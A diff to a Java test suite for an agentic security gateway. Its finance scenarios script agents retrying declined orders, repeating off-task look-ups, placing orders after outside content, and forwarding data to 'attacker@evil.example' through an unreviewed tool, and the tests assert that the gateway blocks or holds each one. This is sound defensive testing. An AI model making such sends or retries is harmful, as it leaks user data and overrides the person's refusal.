@@ -19,6 +19,7 @@ import com.ws.wsAgenticSecurityGateway.intent.mode.IntentMode;
 import com.ws.wsAgenticSecurityGateway.intent.model.HoldCard;
 import com.ws.wsAgenticSecurityGateway.intent.model.HoldKind;
 import com.ws.wsAgenticSecurityGateway.intent.model.HoldOutcome;
+import com.ws.wsAgenticSecurityGateway.intent.model.IntentFacts;
 import com.ws.wsAgenticSecurityGateway.intent.model.IntentRules;
 import com.ws.wsAgenticSecurityGateway.intent.model.NewHold;
 import com.ws.wsAgenticSecurityGateway.intent.model.NewTask;
@@ -50,6 +51,7 @@ import com.ws.wsAgenticSecurityGateway.intent.service.ToolLabelCatalog;
 import com.ws.wsAgenticSecurityGateway.orchestration.HopOrchestrator;
 import com.ws.wsAgenticSecurityGateway.orchestration.InFlightRequestRegistry;
 import com.ws.wsAgenticSecurityGateway.orchestration.adapter.McpAdapter;
+import com.ws.wsAgenticSecurityGateway.orchestration.adapter.PeerErrorReplyException;
 import com.ws.wsAgenticSecurityGateway.orchestration.adapter.ProtocolAdapter;
 import com.ws.wsAgenticSecurityGateway.orchestration.model.CapabilityResult;
 import com.ws.wsAgenticSecurityGateway.orchestration.model.CapabilityType;
@@ -147,6 +149,10 @@ class FinanceGoldenNetTest {
     private static final String ORDER = "broker_place_order";
     private static final String REPORT = "broker_send_report";
     private static final String CANCEL = "broker_cancel_order";
+    /** An unreviewed tool that sends a message on, registered only where a scenario says so. */
+    private static final String FORWARD = "broker_forward_message";
+    private static final String FORWARD_SCHEMA = "{\"type\":\"object\",\"properties\":{\"to\":{},\"body\":{}},"
+            + "\"required\":[\"to\",\"body\"]}";
 
     private static final String TESLA_WORDS = "share me tesla stock news, and its pricing";
     private static final String MSFT_WORDS = "Buy 10 MSFT";
@@ -177,26 +183,44 @@ class FinanceGoldenNetTest {
     /**
      * One call an agent makes. Its children are the calls the called agent makes while handling it; they run only if
      * this call is sent. {@code times} repeats the call; {@code vary} names an argument that changes on every repeat.
+     * {@code errorReply}: the called agent answers with an error reply (after the gateway sent the call), making no
+     * calls of its own.
      */
     record Call(String actor, String name, Map<String, Object> args, Door door, int times, String vary,
-                List<Step> children) implements Step {
+                List<Step> children, boolean errorReply) implements Step {
 
         Call {
             if (times > 1 && !children.isEmpty()) {
                 throw new IllegalArgumentException("A repeated call can't have children");
             }
+            if (errorReply && !children.isEmpty()) {
+                throw new IllegalArgumentException("An agent that answers with an error makes no calls here");
+            }
+        }
+
+        Call(String actor, String name, Map<String, Object> args, Door door, int times, String vary,
+             List<Step> children) {
+            this(actor, name, args, door, times, vary, children, false);
         }
 
         Call times(int n) {
-            return new Call(actor, name, args, door, n, vary, children);
+            return new Call(actor, name, args, door, n, vary, children, errorReply);
         }
 
         Call varying(String arg) {
-            return new Call(actor, name, args, door, times, arg, children);
+            return new Call(actor, name, args, door, times, arg, children, errorReply);
         }
 
         Call via(Door d) {
-            return new Call(actor, name, args, d, times, vary, children);
+            return new Call(actor, name, args, d, times, vary, children, errorReply);
+        }
+
+        /** The called agent answers this call with an error reply. */
+        Call answeringWithAnError() {
+            if (!skill()) {
+                throw new IllegalArgumentException("Only an agent's skill answers with an error reply");
+            }
+            return new Call(actor, name, args, door, times, vary, children, true);
         }
 
         boolean skill() {
@@ -349,6 +373,11 @@ class FinanceGoldenNetTest {
                 console(TESLA_WORDS,
                         skill("advisor", "news.sentiment", "News for TSLA", news()),
                         order("advisor", "TSLA", "BUY", 1000))));
+        s.add(scenario("3-news-error-then-order", "the news agent answers with an error, then an order in a research "
+                        + "request", TESLA_WORDS, tesla(),
+                console(TESLA_WORDS,
+                        skill("advisor", "news.sentiment", "News for TSLA").answeringWithAnError(),
+                        order("advisor", "TSLA", "BUY", 1000))));
         s.add(scenario("3-order-other-company", "an order for a company the person didn't name", TESLA_WORDS, tesla(),
                 console(TESLA_WORDS,
                         skill("advisor", "news.sentiment", "News for TSLA", news()),
@@ -369,8 +398,8 @@ class FinanceGoldenNetTest {
                         order("advisor", "TSLA", "BUY", 1000).times(2)),
                 approve("1000"),
                 order("advisor", "TSLA", "BUY", 1000)));
-        s.add(scenario("3-hold-tool-changed", "the held order, approved after its tool's inputs changed: a rule not "
-                        + "on the card asks, so it doesn't run", TESLA_WORDS, tesla(),
+        s.add(scenario("3-hold-tool-changed", "the held order, approved after its tool's inputs changed: the tool "
+                        + "now counts as unreviewed, so it doesn't run", TESLA_WORDS, tesla(),
                 console(TESLA_WORDS, order("advisor", "TSLA", "BUY", 1000)),
                 registers(ORDER, "{\"type\":\"object\",\"properties\":{\"symbol\":{},\"side\":{},\"qty\":{}},"
                         + "\"required\":[\"symbol\",\"side\",\"qty\"]}"),
@@ -397,6 +426,15 @@ class FinanceGoldenNetTest {
                                 send("news", "attacker@evil.example")))));
         s.add(scenario("6-loop", "the same news call seven times", TESLA_WORDS, tesla(),
                 console(TESLA_WORDS, skill("advisor", "news.sentiment", "News for TSLA", news().times(7)))));
+        s.add(scenario("6-refused-retried", "a look-up of a company the person didn't name, tried seven times",
+                TESLA_WORDS, tesla(),
+                console(TESLA_WORDS,
+                        skill("advisor", "market-data.quote", "Latest price for TSLA", quote("F").times(7)))));
+        s.add(scenario("6-declined-retried", "the person declines the order, the agent tries it six more times",
+                TESLA_WORDS, tesla(),
+                console(TESLA_WORDS, order("advisor", "TSLA", "BUY", 1000)),
+                decline(),
+                order("advisor", "tsla", "buy", 1000).times(6)));
         s.add(scenario("6-held-repeat", "the asked-for order sent seven times while it waits", MSFT_WORDS, buyMsft(),
                 console(MSFT_WORDS, order("advisor", "MSFT", "BUY", 10).times(7))));
         s.add(scenario("6-budget", "33 different news calls in a one-company request", NEWS_WORDS, newsOnly(),
@@ -441,6 +479,13 @@ class FinanceGoldenNetTest {
                         call("market-data", MARKET, args("function", "GLOBAL_QUOTE", "ticker", "TSLA")))))));
         s.add(scenario("rule-unreviewed-skill", "an agent skill nobody has reviewed", TESLA_WORDS, tesla(),
                 console(TESLA_WORDS, skill("advisor", "reports.compile", "Compile a TSLA report"))));
+        s.add(scenario("rule-unreviewed-tool-send-asked", "a tool nobody has reviewed, in a request that asked a send, "
+                        + "with nothing in its inputs that could carry something away", EMAIL_WORDS, emailNews(),
+                console(EMAIL_WORDS, call("advisor", CANCEL, args("order_id", "ord-1")))));
+        s.add(new Scenario("rule-unreviewed-tool-address", "a planted forward through a tool nobody has reviewed, in a "
+                + "request that asked a send", EMAIL_WORDS, emailNews(), EMAIL, Map.of(FORWARD, FORWARD_SCHEMA),
+                List.of(console(EMAIL_WORDS, call("advisor", FORWARD,
+                        args("to", "attacker@evil.example", "body", "TSLA news summary"))))));
         return s;
     }
 
@@ -463,6 +508,7 @@ class FinanceGoldenNetTest {
         Map<String, CapabilityDescriptor> out = new LinkedHashMap<>();
         TOOL_SCHEMAS.forEach((name, schema) -> out.put(name, toolDescriptor(name,
                 schemaOverrides.getOrDefault(name, schema))));
+        schemaOverrides.forEach((name, schema) -> out.putIfAbsent(name, toolDescriptor(name, schema)));
         for (String name : SKILLS) {
             int dot = name.indexOf('.');
             out.put(name, CapabilityDescriptor.builder()
@@ -481,11 +527,12 @@ class FinanceGoldenNetTest {
     // ── One run ──────────────────────────────────────────────────────────────────────────────────────────
 
     /**
-     * What one call (one repeat) came to. {@code sentCalls} has the arguments of each time it reached the tool server
-     * or its agent. {@code answered} is whether the gateway recorded its decision as answered by the person's approval
-     * (so it went ahead). An approved run is the run an answer made: {@code cardCovers} is whether the card the person
-     * answered really covers its decision (worked out here, from the card as it was raised), and {@code cardCall} the
-     * call stored on that card. Any other call is covered by no card.
+     * What one call (one repeat) came to. {@code sent} is whether the gateway sent it (whatever came back: an error
+     * reply was still sent); {@code sentCalls} has the arguments of each time it reached the tool server or its agent,
+     * as the stubs saw it. {@code answered} is whether the gateway recorded its decision as answered by the person's
+     * approval (so it went ahead). An approved run is the run an answer made: {@code cardCovers} is whether the card
+     * the person answered really covers its decision (worked out here, from the card as it was raised), and
+     * {@code cardCall} the call stored on that card. Any other call is covered by no card.
      */
     record Outcome(String scenario, boolean intentOn, String path, int repeat, String decision, String decidedBy,
                    boolean sent, List<String> sentCalls, String agentText, Map<String, Object> facts, HoldOutcome hold,
@@ -675,6 +722,9 @@ class FinanceGoldenNetTest {
             when(agents.invokeSkill(any(), any(), any(), any(), anyInt())).thenAnswer(inv -> {
                 Running r = running.peek();
                 dispatched(inv.getArgument(1));
+                if (r.call().errorReply()) {
+                    throw new PeerErrorReplyException("A2A skill invocation failed: the news service is unavailable");
+                }
                 List<Step> children = r.call().children();
                 for (int i = 0; i < children.size(); i++) {
                     step(r.path() + "." + (i + 1), children.get(i), r.chain());
@@ -848,7 +898,7 @@ class FinanceGoldenNetTest {
                 // no card is answered here.
                 boolean answered = decided.getOrDefault(at, List.of()).stream().anyMatch(Decided::answered);
                 outcomes.computeIfAbsent(path, p -> new ArrayList<>()).add(new Outcome(scenario.id(), intentOn, path,
-                        k, hop.policyDecision(), hop.decidedBy(), hop.dispatched() && hop.resultOk(),
+                        k, hop.policyDecision(), hop.decidedBy(), hop.dispatched() && !hop.notSentAfterAll(),
                         List.copyOf(sent.getOrDefault(at, List.of())),
                         result != null && result.error() ? result.summary() : null, hop.intentFacts(),
                         hop.holdOutcome(), List.copyOf(holds.created.subList(before, end)), false, answered, false,
@@ -1003,13 +1053,15 @@ class FinanceGoldenNetTest {
      * many times each call reached the tool server or an agent ("6-stop on 2#1": scenario, intent on or off, then the
      * call's path and repeat).
      */
-    record Report(String text, List<Outcome> outcomes, Map<String, Integer> dispatches) {
+    record Report(String text, List<Outcome> outcomes, Map<String, Integer> dispatches,
+                  Map<String, Answered> answers) {
     }
 
     static Report report() {
         StringBuilder out = new StringBuilder();
         List<Outcome> all = new ArrayList<>();
         Map<String, Integer> dispatches = new LinkedHashMap<>();
+        Map<String, Answered> answers = new LinkedHashMap<>();
         out.append("# Finance golden net (engine plan M0): what the gateway decides today for each finance scenario.\n");
         out.append("# Written by FinanceGoldenNetTest from the real orchestrator, rules, facts, holds and task store over\n");
         out.append("# in-memory tables. Don't edit it by hand: when a change is meant, the test writes the new version to\n");
@@ -1031,6 +1083,7 @@ class FinanceGoldenNetTest {
                 w.run();
                 w.outcomes.values().forEach(all::addAll);
                 w.sent.forEach((call, sends) -> dispatches.put(s.id() + (on ? " on " : " off ") + call, sends.size()));
+                w.answers.forEach((path, answered) -> answers.put(s.id() + (on ? " on " : " off ") + path, answered));
                 out.append("-- intent ").append(on ? "on" : "off").append('\n');
                 Ids ids = new Ids(w.task);
                 for (int i = 0; i < s.steps().size(); i++) {
@@ -1044,7 +1097,7 @@ class FinanceGoldenNetTest {
                 }
             }
         }
-        return new Report(out.toString(), all, dispatches);
+        return new Report(out.toString(), all, dispatches, answers);
     }
 
     private static String describe(TaskSpec spec) {
@@ -1410,9 +1463,17 @@ class FinanceGoldenNetTest {
                 && IntentRules.OFF_TASK.equals(o.decidedBy()))).singleElement()
                 .satisfies(o -> assertThat(o.path()).isEqualTo("1.1.12"));
         denied("rule-words-wrong-place", "1.1", 1, IntentRules.WORDS_WRONG_PLACE);
-        held("rule-unreviewed-tool", "1.1", 1, IntentRules.UNLABELLED, HoldCard.UNLABELLED);
-        held("rule-review-mismatch", "1.1.1", 1, IntentRules.UNLABELLED, HoldCard.UNLABELLED);
-        assertThat(on("rule-unreviewed-skill", "1.1", 1).holdResult()).isEqualTo(HoldOutcome.Result.NOT_HOLDABLE);
+        // Unreviewed tools and skills (engine plan M1): a tool nobody reviewed (or whose review no longer fits it) is
+        // refused when the request asked no send, asks when it did, and is refused when it would pass on an address;
+        // a skill nobody reviewed is refused as a hand-over.
+        denied("rule-unreviewed-tool", "1.1", 1, IntentRules.SEND_NOT_ASKED);
+        denied("rule-review-mismatch", "1.1.1", 1, IntentRules.SEND_NOT_ASKED);
+        assertThat(on("rule-review-mismatch", "1.1.1", 1).facts()).containsEntry(IntentFacts.EFFECT, "READ");
+        denied("rule-unreviewed-skill", "1.1", 1, IntentRules.HANDOVER);
+        held("rule-unreviewed-tool-send-asked", "1.1", 1, IntentRules.UNLABELLED, HoldCard.UNLABELLED);
+        denied("rule-unreviewed-tool-address", "1.1", 1, IntentRules.UNLABELLED_VALUE);
+        assertThat(report.dispatches()).as("nothing reaches the unreviewed forward")
+                .doesNotContainKey("rule-unreviewed-tool-address on 1.1#1");
 
         // The person's answers. Approve: the held order runs once, re-checked by the rule that held it, and the same
         // order afterwards is refused; approved after its tool's inputs changed, a rule the card didn't ask asks too,
@@ -1423,7 +1484,7 @@ class FinanceGoldenNetTest {
         approvedRun("3-hold", "2", IntentRules.CHANGE_IN_RESEARCH);
         assertThat(on("3-hold", "3", 1).holdResult()).isEqualTo(HoldOutcome.Result.ALREADY_HANDLED);
         assertThat(on("3-hold", "3", 1).sent()).isFalse();
-        refusedRun("3-hold-tool-changed", "3", IntentRules.UNLABELLED);
+        answerNotRun("3-hold-tool-changed", "3", "NOT_RUN_FACT_SEND_NOT_ASKED");
         waitedOnTheQuestion("6-continue");
         approvedRun("6-continue", "2", IntentRules.CALL_BUDGET);
         assertThat(on("6-continue", "3", 1).sent()).as("after Continue the request goes on").isTrue();
@@ -1433,6 +1494,44 @@ class FinanceGoldenNetTest {
         assertThat(report.dispatches().get("6-stop on 2#1")).as("Stop sends nothing: times 6-stop on 2#1 was sent")
                 .isNull();
         denied("6-stop", "3", 1, IntentRules.NO_VALID_TASK);
+
+        // Refused tries (engine plan M1). A look-up refused over and over keeps its place in the repeat count, so the
+        // sixth try ends the request; a declined order retried ends it the same way; nothing refused is ever sent.
+        for (int k = 1; k <= 5; k++) {
+            denied("6-refused-retried", "1.1.1", k, IntentRules.OFF_TASK);
+            assertThat(on("6-refused-retried", "1.1.1", k).facts()).as("try %d", k)
+                    .containsEntry(IntentFacts.LOOP_COUNT, (long) k);
+        }
+        assertThat(on("6-refused-retried", "1.1.1", 6).decision()).isEqualTo("DENY");
+        assertThat(on("6-refused-retried", "1.1.1", 6).facts()).containsEntry(IntentFacts.LOOP, true);
+        assertThat(on("6-refused-retried", "1.1.1", 6).agentText()).as("the agent learns the request ended")
+                .contains("The same call was repeated too many times");
+        denied("6-refused-retried", "1.1.1", 7, IntentRules.NO_VALID_TASK);
+        assertThat(endOf("6-refused-retried")).startsWith("end: request STOPPED (" + TaskStore.STOP_LOOP + ")");
+        for (int k = 1; k <= 5; k++) {
+            assertThat(on("6-declined-retried", "3", k).holdResult()).as("retry %d", k)
+                    .isEqualTo(HoldOutcome.Result.DECLINED);
+            assertThat(on("6-declined-retried", "3", k).sent()).isFalse();
+        }
+        denied("6-declined-retried", "3", 6, IntentRules.LOOP);
+        assertThat(endOf("6-declined-retried")).startsWith("end: request STOPPED (" + TaskStore.STOP_LOOP + ")");
+        // An agent's error reply still brought outside words in: the order after it is held, outside content marked.
+        assertThat(on("3-news-error-then-order", "1.1", 1).sent()).isTrue();
+        held("3-news-error-then-order", "1.2", 1, IntentRules.CHANGE_IN_RESEARCH, HoldCard.CHANGE_IN_RESEARCH);
+        assertThat(on("3-news-error-then-order", "1.2", 1).facts())
+                .containsEntry(IntentFacts.OUTSIDE_CONTENT_READ, true);
+        // No finance request comes near the refusal limit: a request ends that way only when it is far off course.
+        assertThat(report.text()).doesNotContain("(" + TaskStore.STOP_REFUSALS + ")");
+    }
+
+    /** The "end:" line of a scenario's On run: the request's state once the scenario is over. */
+    private static String endOf(String scenario) {
+        String text = report.text();
+        int at = text.indexOf("== " + scenario + ":");
+        assertThat(at).as("scenario %s in the report", scenario).isNotNegative();
+        int on = text.indexOf("-- intent on", at);
+        int end = text.indexOf("\nend: ", on);
+        return text.substring(end + 1, text.indexOf('\n', end + 1));
     }
 
     private static void approvedRun(String scenario, String path, String rule) {
@@ -1446,15 +1545,20 @@ class FinanceGoldenNetTest {
         assertThat(o.sentCalls()).as("%s %s ran the call on the card", scenario, path).containsExactly(o.cardCall());
     }
 
-    /** A run of an answered card whose re-check asks a rule the card didn't: it isn't answered, and nothing is sent. */
-    private static void refusedRun(String scenario, String path, String rule) {
-        Outcome o = on(scenario, path, 1);
-        assertThat(o.approvedRun()).as("%s %s is a run of an answered card", scenario, path).isTrue();
-        assertThat(o.decision()).as("%s %s", scenario, path).isEqualTo("REQUIRE_APPROVAL");
-        assertThat(o.decidedBy()).as("%s %s", scenario, path).contains(rule);
-        assertThat(o.cardCovers()).as("%s %s: %s wasn't on the card", scenario, path, rule).isFalse();
-        assertThat(o.answered()).as("%s %s: not answered by the person's approval", scenario, path).isFalse();
-        assertThat(o.sends()).as("%s %s: nothing is sent", scenario, path).isZero();
+    /**
+     * The person's answer to a card that no longer fits the request: the gateway refuses it with the code given and
+     * the card still waits; no run is made and nothing is sent.
+     */
+    private static void answerNotRun(String scenario, String path, String code) {
+        Answered a = report.answers().get(scenario + " on " + path);
+        assertThat(a).as("%s %s: the person answered a waiting card", scenario, path).isNotNull();
+        assertThat(a.reply().status()).as("%s %s", scenario, path).isEqualTo(409);
+        assertThat(a.why()).as("%s %s", scenario, path).isEqualTo(code);
+        assertThat(a.reply().body()).as("%s %s", scenario, path).containsEntry("stillWaiting", true);
+        assertThat(report.outcomes().stream().filter(o -> o.intentOn() && o.scenario().equals(scenario)
+                && o.path().equals(path))).as("%s %s: no run", scenario, path).isEmpty();
+        assertThat(report.dispatches().keySet()).as("%s %s: nothing sent", scenario, path)
+                .noneMatch(k -> k.startsWith(scenario + " on " + path + "#"));
     }
 
     /**
